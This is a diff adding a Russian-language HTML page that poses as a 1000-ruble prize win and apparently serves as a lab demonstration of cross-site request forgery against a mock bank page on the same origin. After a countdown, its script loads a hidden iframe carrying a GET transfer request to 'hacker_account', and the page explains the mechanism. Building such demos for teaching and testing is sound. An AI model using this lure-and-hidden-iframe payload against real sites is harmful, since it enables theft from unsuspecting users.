@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Гранд-приз • 1000₽</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            background: radial-gradient(circle at 10% 30%, #1a1e2c, #0b0d14);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 24px;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        .glow {
+            position: fixed;
+            width: 100vw;
+            height: 100vh;
+            top: 0;
+            left: 0;
+            background: radial-gradient(circle at 50% 50%, rgba(255,215,0,0.08) 0%, transparent 60%);
+            pointer-events: none;
+        }
+
+        .prize-container {
+            max-width: 720px;
+            width: 100%;
+            background: rgba(18, 22, 33, 0.85);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border-radius: 48px;
+            padding: 48px 40px;
+            box-shadow: 0 30px 60px -15px rgba(0,0,0,0.6), 0 0 0 1px rgba(255,215,0,0.2);
+            border: 1px solid rgba(255,215,0,0.3);
+            position: relative;
+            z-index: 2;
+        }
+
+        .confetti {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-linear-gradient(45deg, 
+                rgba(255,215,0,0.1) 0px, 
+                rgba(255,215,0,0.1) 10px,
+                transparent 10px, 
+                transparent 20px);
+            pointer-events: none;
+            border-radius: inherit;
+        }
+
+        .prize-header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .prize-header h1 {
+            font-size: 3.2rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ffe77a, #ffb347);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 12px;
+            text-shadow: 0 0 30px rgba(255,200,0,0.3);
+            letter-spacing: -1px;
+        }
+
+        .prize-amount {
+            font-size: 4.5rem;
+            font-weight: 900;
+            color: #fff;
+            text-shadow: 0 0 20px #ffd700, 0 0 40px #ffaa00;
+            margin: 20px 0;
+            line-height: 1;
+        }
+
+        .prize-amount small {
+            font-size: 1.8rem;
+            font-weight: 500;
+            opacity: 0.9;
+        }
+
+        .gift-box {
+            font-size: 5rem;
+            margin: 20px 0;
+            animation: float 3s ease-in-out infinite;
+            filter: drop-shadow(0 10px 20px rgba(255,215,0,0.4));
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-15px); }
+        }
+
+        .attack-message {
+            background: linear-gradient(145deg, #2a2f45, #1e2335);
+            border-radius: 60px;
+            padding: 20px 32px;
+            color: #ffe484;
+            font-size: 1.5rem;
+            font-weight: 700;
+            margin: 32px 0 24px;
+            box-shadow: inset 0 2px 5px rgba(0,0,0,0.5), 0 10px 20px rgba(0,0,0,0.3);
+            border: 1px solid rgba(255,215,0,0.3);
+            text-align: center;
+            letter-spacing: 1px;
+        }
+
+        .timer {
+            font-size: 4rem;
+            font-weight: 900;
+            color: #ffd700;
+            text-shadow: 0 0 30px #ffaa00;
+            margin: 10px 0;
+            text-align: center;
+        }
+
+        .attack-info {
+            margin-top: 48px;
+            background: rgba(10, 12, 18, 0.8);
+            border-radius: 28px;
+            padding: 28px;
+            border: 1px solid rgba(255,75,75,0.3);
+            backdrop-filter: blur(10px);
+        }
+
+        .attack-info h3 {
+            color: #ff8a8a;
+            font-size: 1.6rem;
+            font-weight: 700;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .attack-info h3::before {
+            content: "⚠️";
+            font-size: 1.8rem;
+        }
+
+        .victim-status {
+            background: #151b26;
+            border-radius: 20px;
+            padding: 20px;
+            margin-bottom: 24px;
+            border-left: 8px solid #ff4d4d;
+        }
+
+        .status-dot {
+            display: inline-block;
+            width: 14px;
+            height: 14px;
+            background: #44ff44;
+            border-radius: 50%;
+            box-shadow: 0 0 15px #00ff00;
+            margin-right: 10px;
+            animation: pulse-green 1.5s infinite;
+        }
+
+        @keyframes pulse-green {
+            0% { opacity: 1; box-shadow: 0 0 10px #00ff00; }
+            50% { opacity: 0.5; box-shadow: 0 0 20px #00ff00; }
+            100% { opacity: 1; box-shadow: 0 0 10px #00ff00; }
+        }
+
+        .code-block {
+            background: #0a0c12;
+            border-radius: 16px;
+            padding: 20px;
+            margin: 20px 0;
+            border-left: 6px solid #00d8ff;
+            font-family: 'Fira Code', monospace;
+            font-size: 0.95rem;
+            overflow-x: auto;
+            color: #bbd6ff;
+            box-shadow: inset 0 0 15px rgba(0,0,0,0.6);
+        }
+
+        .attack-details {
+            background: rgba(255,70,70,0.08);
+            border-radius: 16px;
+            padding: 24px;
+            margin-top: 20px;
+        }
+
+        .attack-details h4 {
+            color: #ffa5a5;
+            margin-bottom: 16px;
+            font-size: 1.2rem;
+        }
+
+        .attack-details ul {
+            list-style: none;
+        }
+
+        .attack-details li {
+            margin-bottom: 12px;
+            color: #d4e0ff;
+            display: flex;
+            align-items: baseline;
+            gap: 12px;
+            font-size: 1rem;
+        }
+
+        .attack-details li::before {
+            content: "▹";
+            color: #ffaa33;
+            font-weight: bold;
+        }
+
+        .badge {
+            display: inline-block;
+            background: rgba(255,215,0,0.15);
+            border: 1px solid rgba(255,215,0,0.4);
+            border-radius: 100px;
+            padding: 6px 16px;
+            font-size: 0.85rem;
+            color: #ffd966;
+            margin-top: 16px;
+        }
+
+        .hidden-iframe {
+            display: none;
+        }
+
+        @media (max-width: 600px) {
+            .prize-container { padding: 32px 24px; }
+            .prize-header h1 { font-size: 2.4rem; }
+            .prize-amount { font-size: 3rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="glow"></div>
+    <div class="prize-container">
+        <div class="confetti"></div>
+        <div class="prize-header">
+            <h1>ПОБЕДИТЕЛЬ</h1>
+            <div class="prize-amount">₽1,000</div>
+            <div style="color: rgba(255,255,255,0.7); font-size: 1.2rem;">мгновенный денежный приз</div>
+        </div>
+        
+        <div class="gift-box">
+            🎁
+        </div>
+        
+        <div class="attack-message" id="attackMessage">
+            ⚡ АКТИВАЦИЯ ПРИЗА ЧЕРЕЗ 3 СЕКУНДЫ ⚡
+        </div>
+        
+        <div class="timer" id="countdown">3</div>
+        
+        <div style="display: flex; gap: 16px; justify-content: center; margin-bottom: 24px;">
+            <a href="#" id="bankLink" target="_blank" style="background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.2); color: white; padding: 14px 28px; border-radius: 40px; text-decoration: none; font-weight: 600; backdrop-filter: blur(4px); transition: 0.2s;">🏦 Открыть банк</a>
+        </div>
+        
+        <div class="attack-info">
+            <h3>CSRF-АТАКА АКТИВНА</h3>
+            
+            <div class="victim-status">
+                <div style="display: flex; align-items: center; margin-bottom: 16px;">
+                    <span class="status-dot"></span>
+                    <span style="font-weight: 700; font-size: 1.2rem; color: #fff;">СТАТУС: АТАКА</span>
+                </div>
+                <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 16px; color: #cbd5e1;">
+                    <div>🎯 Цель:</div>
+                    <div style="font-weight: 600;">SecureBank</div>
+                    <div>👤 Жертва:</div>
+                    <div style="font-weight: 600;">пользователь банка</div>
+                    <div>💰 Сумма:</div>
+                    <div style="font-weight: 700; color: #ffaa33;">₽1,000</div>
+                    <div>🏦 Счет:</div>
+                    <div style="font-family: monospace;">hacker_account</div>
+                </div>
+            </div>
+            
+            <div class="code-block">
+                <div style="color: #80d4ff; margin-bottom: 12px; display: flex; justify-content: space-between;">
+                    <span>// CSRF Payload (GET в iframe)</span>
+                    <span style="background: #ff4d4d; color: white; padding: 4px 12px; border-radius: 20px; font-size: 0.8rem;">авто-отправка</span>
+                </div>
+                <pre style="margin: 0; color: #b3e0ff;">
+GET /vulnerable-bank.html?amount=1000&account=hacker_account&description=CSRF+%D0%90%D0%A2%D0%90%D0%9A%D0%90</pre>
+            </div>
+            
+            <div class="attack-details">
+                <h4>🔬 МЕХАНИЗМ ЭКСПЛУАТАЦИИ</h4>
+                <ul>
+                    <li>Невидимый iframe загружает страницу банка с параметрами перевода</li>
+                    <li>Банк обрабатывает GET-параметры и списывает деньги</li>
+                    <li>Данные сохраняются в localStorage</li>
+                    <li>Открытая вкладка банка автоматически синхронизируется</li>
+                    <li>Баланс жертвы уменьшается на 1000₽</li>
+                </ul>
+                <div class="badge">
+                    ⚠️ Это демонстрация реальной CSRF-уязвимости
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <iframe name="csrfFrame" class="hidden-iframe"></iframe>
+
+    <script>
+        // Определяем URL банка (текущий origin + vulnerable-bank.html)
+        const baseUrl = window.location.origin + '/vulnerable-bank.html';
+        const attackUrl = baseUrl + '?amount=1000&account=hacker_account&description=CSRF+%D0%90%D0%A2%D0%90%D0%9A%D0%90';
+        
+        // Ссылка на банк
+        document.getElementById('bankLink').href = baseUrl;
+
+        let count = 3;
+        const countdownEl = document.getElementById('countdown');
+        const attackMessage = document.getElementById('attackMessage');
+
+        function performCSRF() {
+            // Создаём невидимый iframe и загружаем в него страницу банка с параметрами атаки
+            const iframe = document.createElement('iframe');
+            iframe.style.display = 'none';
+            iframe.name = 'csrf_' + Math.random();
+            iframe.src = attackUrl;
+            document.body.appendChild(iframe);
+
+            // Удалим iframe через 2 секунды (после загрузки)
+            setTimeout(() => {
+                document.body.removeChild(iframe);
+            }, 2000);
+
+            attackMessage.innerHTML = '✅ АТАКА ВЫПОЛНЕНА! ПЕРЕВОД ОТПРАВЛЕН';
+            attackMessage.style.background = 'linear-gradient(145deg, #1e4a2c, #0f3a1e)';
+            attackMessage.style.color = '#b7eb8f';
+            attackMessage.style.borderColor = '#52c41a';
+            
+            const success = document.createElement('div');
+            success.style.marginTop = '20px';
+            success.style.padding = '16px';
+            success.style.background = 'rgba(82,196,26,0.15)';
+            success.style.border = '1px solid #52c41a';
+            success.style.borderRadius = '16px';
+            success.style.color = '#d9f7be';
+            success.style.fontWeight = '600';
+            success.innerHTML = '✅ CSRF-АТАКА УСПЕШНА! 1000₽ переведены на счёт hacker_account. Баланс в банке обновится автоматически.';
+            document.querySelector('.attack-info').appendChild(success);
+        }
+
+        const timer = setInterval(() => {
+            count--;
+            countdownEl.textContent = count;
+            if (count === 0) {
+                clearInterval(timer);
+                countdownEl.textContent = '🚀';
+                performCSRF();
+            }
+        }, 1000);
+    </script>
+</body>
+</html>
